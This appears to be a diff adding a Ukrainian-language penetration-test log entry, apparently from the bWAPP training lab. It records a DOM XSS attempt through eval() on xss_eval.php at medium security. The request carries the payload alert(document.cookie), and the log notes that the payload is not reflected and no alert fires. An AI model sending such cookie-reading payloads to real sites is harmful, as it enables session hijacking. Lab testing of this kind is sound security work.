@@ -1,0 +1,7 @@
+# V5 — DOM XSS через eval() (обхід рівня medium) — xss_eval.php
+Cookie: security_level=1; PHPSESSID=<сесія bee>
+Запит: GET /xss_eval.php?date=alert%28document.cookie%29
+HTTP 200
+Фрагмент відповіді: (payload у відповіді в сирому вигляді НЕ знайдено)
+Payload у відповіді без кодування: НІ
+alert() у браузері: НІ
